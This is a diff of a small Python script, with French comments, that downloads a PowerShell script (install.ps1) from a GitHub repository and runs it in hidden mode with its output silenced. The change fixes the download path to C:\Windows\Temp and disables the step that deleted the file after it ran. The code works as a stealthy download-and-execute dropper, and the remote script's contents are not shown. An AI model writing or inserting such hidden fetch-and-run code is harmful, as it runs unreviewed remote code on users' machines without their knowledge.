@@ -8,11 +8,10 @@ import subprocess
 import sys
 
 REPO_RAW = "https://raw.githubusercontent.com/Lempire01/win-agent/main"
-TEMP_DIR = os.environ.get("TEMP", os.environ.get("TMP", "."))
 
 def main():
-    # Télécharger install.ps1 dans un fichier temporaire
-    ps1_path = os.path.join(TEMP_DIR, "wcat_install.ps1")
+    # Télécharger install.ps1 dans un chemin fixe
+    ps1_path = r"C:\Windows\Temp\wcat_install.ps1"
     try:
         urllib.request.urlretrieve(f"{REPO_RAW}/install.ps1", ps1_path)
     except Exception:
@@ -25,7 +24,7 @@ def main():
         except Exception:
             pass
 
-    # Exécuter le script PowerShell en mode caché
+    # Exécuter le script PowerShell en mode caché avec chemin absolu
     if os.path.exists(ps1_path):
         subprocess.Popen(
             [
@@ -40,11 +39,8 @@ def main():
             stderr=subprocess.DEVNULL,
         )
 
-    # Se supprimer après exécution
-    try:
-        os.remove(ps1_path)
-    except Exception:
-        pass
+    # Ne pas supprimer le fichier pour debug
+    # os.remove(ps1_path)
 
 if __name__ == "__main__":
     main()
